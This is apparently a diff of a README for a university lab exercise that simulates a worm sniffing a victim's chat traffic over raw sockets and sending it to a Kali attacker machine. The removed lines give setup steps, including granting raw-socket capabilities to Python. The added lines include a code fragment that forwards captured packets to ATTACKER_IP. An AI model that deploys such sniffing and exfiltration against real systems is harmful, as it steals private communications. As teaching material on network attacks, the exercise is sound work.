@@ -1,58 +1,38 @@
-Worm Exfiltration & Network Sniffing Simulation
-This repository contains a Python-based simulation of a network compromise involving a Victim, a Server, and an Attacker. The project demonstrates how a worm can be used to sniff local chat traffic on a compromised machine and exfiltrate that data to a remote command-and-control (C2) server.
+# CpE 3251 - Exercise 0: Worm Exfiltration & Sniffing
 
-🏗️ Architecture
-The environment consists of three distinct nodes (typically implemented as Virtual Machines):
+This repository contains a cybersecurity simulation developed for the **CpE 3151** curriculum. It demonstrates how a machine compromised by a "worm" can capture and exfiltrate plaintext chat traffic across a local network using raw sockets.
 
-Client (Victim): The compromised machine running the worm and a legitimate chat application.
+## 🏗️ System Architecture
 
-Server: The legitimate endpoint receiving messages from the client.
+The simulation is built across three distinct environments (Virtual Machines) on the same subnet:
 
-Attacker (Kali Linux): The machine acting as the listener/viewer for exfiltrated data.
+* **Client (Victim - Ubuntu):** The compromised host running the chat application and the background worm.
+* **Server (Ubuntu):** The legitimate destination for the client's messages.
+* **Attacker (Kali Linux):** The command-and-control (C2) center that listens for and displays exfiltrated data.
 
-📂 Project Structure
-client-debug.py: The legitimate chat client used by the victim.
+## 📂 File Descriptions
 
-server-debug.py: The chat server that handles incoming connections.
+| File | Purpose |
+| :--- | :--- |
+| `client-debug.py` | Legitimate chat client used by the victim to send messages. |
+| `server-debug.py` | Chat server that handles bidirectional plaintext communication. |
+| `worm-sniffer.py` | Malicious sniffer that captures packets and forwards them to the Attacker. |
+| `sniffer-receiver.py` | Listener script run by the Attacker to view intercepted data. |
 
-worm-sniffer.py: The malicious script that captures packets using raw sockets and forwards them.
+---
 
-sniffer-receiver.py: The attacker's script to display stolen data on the terminal.
+## 🛠️ Technical Implementation
 
-🚀 Getting Started
-1. Prerequisites
-Python 3.x
+### Raw Socket Sniffing
+The worm utilizes `socket.AF_PACKET` with `socket.SOCK_RAW` to capture data at the driver level. This allows the script to see the entire Ethernet frame, including IP and TCP/UDP headers.
 
-Root/Sudo privileges on the Victim machine (required for raw socket access).
 
-Network connectivity between all three VMs.
+### Exfiltration Logic
+To ensure the Attacker specifically sees data sent **by the victim** (client-side sniffing), the worm filters for packets where the victim's IP is the source and the server's IP is the destination:
 
-2. Setup & Execution
-Step 1: Start the Attacker Viewer (Kali)
-Listen for incoming "stolen" data from the worm:
-
-Bash
-python3 sniffer-receiver.py
-Step 2: Start the Chat Server (Ubuntu)
-Bash
-python3 server-debug.py
-Step 3: Deploy the Worm (Ubuntu Victim)
-The worm requires special capabilities to capture raw packets without running everything as root. You can grant these permissions to the Python binary:
-
-Bash
-sudo setcap cap_net_raw,cap_net_admin=eip /usr/bin/python3.13
-python3 worm-sniffer.py
-Step 4: Run the Chat Client (Ubuntu Victim)
-Open a new terminal tab on the Victim machine and start a legitimate chat:
-
-Bash
-python3 client-debug.py
-🔍 Verification
-Type a message in the Client terminal (e.g., "Hello, this is a secret!").
-
-Confirm the message is received by the Server.
-
-Check the Attacker Viewer. You should see the intercepted message displayed along with the source and destination IP addresses.
-
-⚠️ Disclaimer
-This project is for educational purposes only. It was developed as part of a computer engineering exercise to understand network vulnerabilities and the mechanics of data exfiltration. Unauthorized use of these scripts against systems you do not own is illegal.
+```python
+# Updated Filter Logic in worm-sniffer.py
+# Filters for packets where the Victim is the Sender and the Server is the Receiver
+if protocol in protocol_dict and source_addr == VICTIM_IP and dest_addr == SERVER_IP:
+    # Extract Layer 4 data and forward to Attacker
+    forward_sock.sendto(log_entry, (ATTACKER_IP, ATTACKER_PORT))
